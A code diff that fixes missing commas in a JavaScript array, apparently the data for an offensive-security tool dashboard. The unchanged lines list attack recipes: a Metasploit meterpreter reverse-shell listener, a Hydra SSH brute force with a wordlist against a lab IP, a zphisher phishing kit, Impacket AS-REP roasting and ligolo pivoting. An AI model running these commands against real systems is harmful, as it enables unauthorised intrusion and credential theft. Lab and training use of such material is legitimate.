@@ -596,7 +596,7 @@
               exploit: "# Run AI Knowledge Core Surface Audit\npython3 dx08_query.py --target \"enterprise-target.local\" --audit",
               impact: "# Exporting AI analysis summary\n./dx08_ai --report-generate --output ./audit_summary.json" },
             { id: 1, theater: 'red', code: "MSF", color: "#ff2a51", category: "[RED-TEAM ATTACK MATRIX]", filter: "EXPLOIT", name: "01. Metasploit C2 & Attack Analysis",
-              setup: "# [INSTALLATION: Metasploit Framework]\nsudo apt-get update && (sudo apt-get install -y metasploit-framework postgresql || echo \"[FALLBACK] Kali repo required for metasploit-framework\") && (sudo systemctl enable --now postgresql && sudo msfdb init || true)"
+              setup: "# [INSTALLATION: Metasploit Framework]\nsudo apt-get update && (sudo apt-get install -y metasploit-framework postgresql || echo \"[FALLBACK] Kali repo required for metasploit-framework\") && (sudo systemctl enable --now postgresql && sudo msfdb init || true)",
               exploit: "msfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT 4444\nexploit -j -z",
               impact: "sessions -i 1\nsysinfo\ngetuid" },
             { id: 2, theater: 'black', code: "SQL", color: "#ff9100", category: "EXPLOITATION & DATABASE TAKEOVER", filter: "EXPLOIT", name: "02. Sqlmap DB Takeover Guide",
@@ -608,7 +608,7 @@
               exploit: "bash /opt/zphisher/repo/zphisher.sh",
               impact: "ls -la /opt/zphisher/repo/.server/www 2>/dev/null || true" },
             { id: 4, theater: 'black', code: "HYD", color: "#ffea00", category: "CREDENTIAL HARVESTING & SOCIAL ENG", filter: "CRACK", name: "04. THC Hydra Bruteforce Matrix",
-              setup: "sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev && (sudo apt-get install -y wordlists || true)"
+              setup: "sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev && (sudo apt-get install -y wordlists || true)",
               exploit: "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.25 -t 16 -f -V",
               impact: "ssh admin@10.10.10.25" },
             { id: 5, theater: 'black', code: "JOHN", color: "#00f2ff", category: "HASH CRACKING DIVISION", filter: "CRACK", name: "05. John the Ripper Hash Guide",
@@ -664,7 +664,7 @@
               exploit: "ip route add 10.20.30.0/24 dev ligolo",
               impact: "ip route show dev ligolo" },
             { id: 18, theater: 'red', code: "IMP", color: "#ff9100", category: "ACTIVE DIRECTORY & PROTOCOLS", filter: "EXPLOIT", name: "18. Impacket AD & SMB Suite",
-              setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (sudo apt-get install -y python3-impacket || pipx install impacket) && pipx ensurepath"
+              setup: "sudo apt-get update && sudo apt-get install -y python3-venv pipx && (sudo apt-get install -y python3-impacket || pipx install impacket) && pipx ensurepath",
               exploit: "impacket-GetNPUsers lab.local/ -usersfile users.txt -no-pass -dc-ip 10.10.10.10",
               impact: "impacket-rpcdump @10.10.10.10 | head -n 25" },
             { id: 19, theater: 'red', code: "MYT", color: "#b026ff", category: "ENTERPRISE C2 & PIVOTING", filter: "LATERAL", name: "19. Mythic C2 Control Plane",
